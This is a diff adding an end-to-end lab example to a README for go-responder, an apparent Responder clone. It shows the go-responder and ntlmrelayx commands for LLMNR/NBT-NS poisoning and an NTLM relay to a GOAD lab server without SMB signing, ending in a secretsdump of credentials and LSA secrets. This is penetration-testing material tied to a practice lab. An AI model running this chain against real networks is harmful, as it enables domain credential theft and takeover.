@@ -211,6 +211,30 @@ sudo ./go-responder-linux-amd64 -i eth0 -no-smb -v
 sudo ntlmrelayx.py -tf targets.txt -smb2support
 ```
 
+#### End-to-end example: validated against GOAD-Light
+
+The complete chain: LLMNR/NBT-NS/mDNS poisoning, relayed to a member server where SMB signing is not required, ending in a full SAM/LSA dump.
+
+```bash
+# go-responder: poison the segment, hand ports 445/80 to the relay (poisoners stay up)
+sudo ./release/go-responder-linux-amd64 -i vboxnet0 -v -no-smb -no-http
+
+# ntlmrelayx: relay to the signing-disabled member server, keep the sessions
+ntlmrelayx.py -t smb://192.168.56.22 -smb2support -socks
+```
+
+**1. go-responder poisons the LLMNR / NBT-NS / mDNS name lookups on the segment:**
+
+![go-responder poisoning LLMNR, NBT-NS and mDNS](docs/img/go-responder-poisoning.png)
+
+**2. a poisoned domain-admin authentication is relayed to CASTELBLACK (`signing:False`) and held as a live SOCKS session (AdminStatus TRUE):**
+
+![ntlmrelayx holding the relayed domain-admin SOCKS session](docs/img/ntlmrelayx-socks-admin.png)
+
+**3. secretsdump through the relayed session pulls CASTELBLACK's SAM, cached domain credentials, and LSA secrets:**
+
+![secretsdump of CASTELBLACK through the relayed session](docs/img/relay-secretsdump-castelblack.png)
+
 ### Testing against GOAD (Game of Active Directory)
 
 GOAD lab: `vboxnet6`, attacker IP `192.168.62.1`, WINTERFELL DC `192.168.62.11`.
